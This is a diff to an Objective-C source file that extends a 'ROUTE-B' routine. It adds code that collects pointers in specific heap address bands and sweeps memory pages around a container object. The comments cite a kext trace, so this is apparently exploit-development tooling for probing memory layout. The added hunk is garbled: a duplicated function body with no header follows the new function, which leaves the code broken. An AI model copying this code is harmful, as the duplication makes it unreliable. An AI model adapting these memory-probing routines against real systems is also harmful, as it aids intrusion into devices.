@@ -1407,6 +1407,27 @@ static void RouteBCollectRecF3(uint64_t v) {
         if (gRouteBRecF3[i] == v) return;
     if (gRouteBRecF3N < 32) gRouteBRecF3[gRouteBRecF3N++] = v;
 }
+// beta160: the container's heapObj band. The container (win+0xb70) sits
+// in band 0xfe1a (chain-0906) -- the heapObj band (0xfe1e/0xfe2e) is
+// ADJACENT. Collect the container + 0x2000..0x20000 range around it and
+// sweep the 0x4000 pages.
+static uint64_t gRouteBContBand[8];
+static NSUInteger gRouteBContBandN = 0;
+static void RouteBCollectContBand(uint64_t v) {
+    if (!RouteBPointerPlausible(v)) return;
+    uint64_t band = (v >> 32) & 0xffff;
+    if (band < 0xfd00 || band > 0xfeff) return;
+    for (NSUInteger i = 0; i < gRouteBContBandN; i += 1)
+        if (gRouteBContBand[i] == v) return;
+    if (gRouteBContBandN < 8) gRouteBContBand[gRouteBContBandN++] = v;
+}
+    if (!RouteBPointerPlausible(v)) return;
+    uint64_t band = (v >> 32) & 0xffff;
+    if (band < 0xfd00 || band > 0xfeff) return;
+    for (NSUInteger i = 0; i < gRouteBRecF3N; i += 1)
+        if (gRouteBRecF3[i] == v) return;
+    if (gRouteBRecF3N < 32) gRouteBRecF3[gRouteBRecF3N++] = v;
+}
 static void RouteBCollectRecVal7(uint64_t v) {
     if (!RouteBPointerPlausible(v)) return;
     uint64_t band = (v >> 32) & 0xffff;
@@ -3242,6 +3263,10 @@ typedef struct {
                 if (off >= 0x618 && off <= 0x7f8 &&
                     ((off - 0x618) % 0x20) == 0)
                     RouteBCollectRecF3(w);
+            // beta160: the container itself (win+0xb70) -> collect its
+            // band for the 0x4000-page sweep.
+            if (off == 0xb70)
+                RouteBCollectContBand(w);
             }
             [self routeBCrumb:[NSString stringWithFormat:
                 @"ROUTE-B %@ cnode dump done", tag]];
@@ -3547,6 +3572,22 @@ typedef struct {
                 zweep("recf3", gRouteBRecF3[fi], 0x200);
             [self routeBCrumb:[NSString stringWithFormat:
                 @"ROUTE-B %@ RECF3SWEEP done", tag]];
+            // beta160: the container's heapObj band -- sweep the 0x4000
+            // pages around the container +/-0x20000 (up to 8 pages).
+            [self routeBCrumb:[NSString stringWithFormat:
+                @"ROUTE-B %@ CONBANDSWEEP start n=%lu", tag,
+                (unsigned long)gRouteBContBandN]];
+            for (NSUInteger bi = 0; bi < gRouteBContBandN; bi += 1) {
+                uint64_t obj = gRouteBContBand[bi];
+                for (int d = -2; d <= 2; d += 1) {
+                    uint64_t base = (obj & ~0xfffffull) +
+                        (uint64_t)d * 0x20000ull;
+                    if (d < 0) base -= 0x1000;
+                    zweepPages("contband", base, 0x4000);
+                }
+            }
+            [self routeBCrumb:[NSString stringWithFormat:
+                @"ROUTE-B %@ CONBANDSWEEP done", tag]];
             // beta145: the 0xfe2513 window band (the program-load heap per
             // the kext trace). Sweep the first 16 distinct objects, each
             // +/-0x100 (256 reads each = 4k total).
